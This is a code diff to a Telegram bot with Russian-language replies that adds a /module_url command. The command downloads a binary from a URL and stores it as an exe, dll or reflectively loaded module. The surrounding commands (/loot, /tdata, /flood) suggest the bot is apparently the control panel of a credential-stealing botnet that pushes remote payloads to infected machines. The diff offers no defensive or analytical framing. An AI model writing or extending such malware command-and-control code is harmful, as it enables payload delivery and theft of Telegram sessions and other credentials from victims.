@@ -416,6 +416,33 @@ class Bot:
             f"({MOD_WAIT['kind']}). /cancel — отмена."
         )
 
+    async def cmd_module_url(self, msg: Message) -> None:
+        parts = (msg.text or "").split()
+        if len(parts) < 2 or not parts[1].startswith(("http://", "https://")):
+            await msg.answer("Использование: /module_url <http(s)-url> [имя] [ver] [exe|dll|reflect]")
+            return
+        url = parts[1]
+        name = parts[2][:64] if len(parts) > 2 else "module"
+        ver = parts[3][:32] if len(parts) > 3 else "0.1.0"
+        kind = parts[4] if len(parts) > 4 and parts[4] in {"exe", "dll", "reflect"} else "exe"
+        import aiohttp
+        async with aiohttp.ClientSession() as sess:
+            try:
+                async with sess.get(url, timeout=aiohttp.ClientTimeout(total=60)) as resp:
+                    if resp.status != 200:
+                        await msg.answer(f"❌ HTTP {resp.status}")
+                        return
+                    blob = await resp.read()
+            except aiohttp.ClientError as exc:
+                await msg.answer(f"❌ {html.escape(str(exc))}")
+                return
+        try:
+            man = await modules.store_module(name, blob, ver, kind)
+        except modules.ModuleError as exc:
+            await msg.answer(f"❌ {html.escape(str(exc))}")
+            return
+        await msg.answer(f"📦 <code>{man['module_id']}</code> · [{kind}] · {len(blob)} Б")
+
     async def cmd_loot(self, msg: Message) -> None:
         rows = await store.loot(None, 20)
         if not rows:
@@ -1039,6 +1066,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("mdelete"))(bot.cmd_mdelete)
     r.message(Command("cancel"))(bot.cmd_cancel)
     r.message(Command("loot"))(bot.cmd_loot)
+    r.message(Command("module_url"))(bot.cmd_module_url)
     r.message(Command("tdata"))(bot.cmd_tdata)
     r.message(Command("flood"))(bot.cmd_flood)
     r.message(Command("flood_stop"))(bot.cmd_flood_stop)
